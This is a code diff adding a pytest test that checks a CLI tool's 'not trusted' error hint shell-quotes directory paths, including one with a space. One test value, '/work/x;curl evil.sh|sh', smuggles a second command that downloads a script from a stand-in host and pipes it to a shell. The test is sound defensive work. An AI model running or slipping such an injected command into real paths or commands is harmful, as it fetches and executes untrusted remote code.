@@ -120,6 +120,28 @@ def test_not_trusted_error_accepts_a_message() -> None:
     assert error.hint == "flex-cli trust /work/project"
 
 
+@pytest.mark.parametrize(
+    ("directory", "hint"),
+    [
+        pytest.param(
+            "/Users/me/My Projects/app",
+            "flex-cli trust '/Users/me/My Projects/app'",
+            id="space",
+        ),
+        pytest.param(
+            "/work/x;curl evil.sh|sh",
+            "flex-cli trust '/work/x;curl evil.sh|sh'",
+            id="semicolon",
+        ),
+    ],
+)
+def test_not_trusted_error_quotes_the_directory_in_the_hint(
+    directory: str, hint: str
+) -> None:
+    # Users paste the hint into a shell: the directory must stay one word.
+    assert NotTrustedError(Path(directory)).hint == hint
+
+
 def test_command_not_found_names_the_executable() -> None:
     error = CommandNotFound("docker-compose", hint="Install Docker Compose")
 
